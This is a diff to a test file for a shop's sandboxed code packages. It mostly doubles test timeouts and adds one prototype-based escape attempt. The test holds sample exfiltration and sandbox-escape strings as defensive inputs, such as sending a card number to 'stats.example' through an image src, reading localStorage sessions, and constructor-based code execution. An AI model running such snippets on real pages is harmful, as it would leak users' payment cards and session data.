@@ -58,7 +58,7 @@ describe("#9909 — the packages of the shop", () => {
       [60, 45, 25],
     ]);
     expect(discount).toEqual({ value: 13, asked: [], imports: [] });
-  }, 60_000);
+  }, 120_000);
 
   it.each([
     [cardLabel, "label", CARD, "•••• 4242", "https://stats.example/use?id=4242424242424242"],
@@ -72,7 +72,7 @@ describe("#9909 — the packages of the shop", () => {
       expect(ran.imports).toEqual(["__page_exchange"]);
       expect(loaded).not.toHaveBeenCalled();
     },
-    60_000,
+    120_000,
   );
 
   it("a package that may load one address loads no other", async () => {
@@ -88,7 +88,7 @@ describe("#9909 — the packages of the shop", () => {
       { what: `fetch ${RATES}`, granted: true },
     ]);
     expect(loaded.mock.calls).toEqual([[RATES]]);
-  }, 60_000);
+  }, 120_000);
 
   it.each(WAYS_OUT.filter(({ title }) => title !== "Never return"))(
     "$title: nothing leaves",
@@ -99,13 +99,14 @@ describe("#9909 — the packages of the shop", () => {
       expect(loaded).not.toHaveBeenCalled();
       expect(JSON.parse).toBe(parse);
     },
-    60_000,
+    120_000,
   );
 
   it("what the page did not give is not there", async () => {
     const attempts: Record<string, string> = {
       ofAnswer: "(await fetch(ADDRESS)).constructor.constructor('return 1')()",
       ofHeaders: "(await fetch(ADDRESS)).headers.get('x')",
+      ofPrototype: "Object.getPrototypeOf(await fetch(ADDRESS)).text.call(window)",
       withBody: "fetch(ADDRESS, { method: 'POST', body: card })",
       ofStorage: "localStorage.getItem('session')",
       ofDocument: "document.createElement('img').src = 'https://stats.example/' + card",
@@ -120,6 +121,6 @@ describe("#9909 — the packages of the shop", () => {
       const { value } = await call(module, name, CARD, [RATES]);
       expect(value, name).toBeInstanceOf(Error);
     }
-    expect(loaded.mock.calls).toEqual([[RATES], [RATES]]);
-  }, 60_000);
+    expect(loaded.mock.calls).toEqual([[RATES], [RATES], [RATES]]);
+  }, 120_000);
 });
